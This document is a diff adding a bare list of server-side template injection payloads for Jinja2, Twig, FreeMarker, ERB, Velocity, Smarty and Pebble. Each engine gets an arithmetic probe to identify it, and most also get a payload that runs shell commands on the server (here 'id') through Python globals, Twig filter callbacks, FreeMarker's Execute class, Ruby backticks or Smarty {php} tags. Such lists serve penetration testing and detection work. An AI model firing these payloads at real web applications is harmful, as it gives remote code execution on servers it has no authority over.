@@ -1,0 +1,28 @@
+# Jinja2 (Python) - {{7*'7'}} -> 7777777
+{{7*'7'}}
+{{''.__class__.__mro__[1].__subclasses__()}}
+{{config.__class__.__init__.__globals__['os'].popen('id').read()}}
+
+# Twig (PHP) - {{7*'7'}} -> 49
+{{7*'7'}}
+{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("id")}}
+
+# FreeMarker (Java) - ${7*7} -> 49
+${7*7}
+<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
+
+# ERB (Ruby) - <%= 7*7 %> -> 49
+<%= 7*7 %>
+<%= `id` %>
+
+# Velocity (Java) - #set($x=7*7)${x} -> 49
+#set($x=7*7)${x}
+#set($str=$class.inspect("java.lang.Runtime").type)
+
+# Smarty (PHP) - {7*7} -> 49
+{7*7}
+{php}echo `id`;{/php}
+
+# Pebble (Java) - {{7*7}} -> 49
+{{7*7}}
+{% for i in range(0,3) %}{{i*i}}{% endfor %}
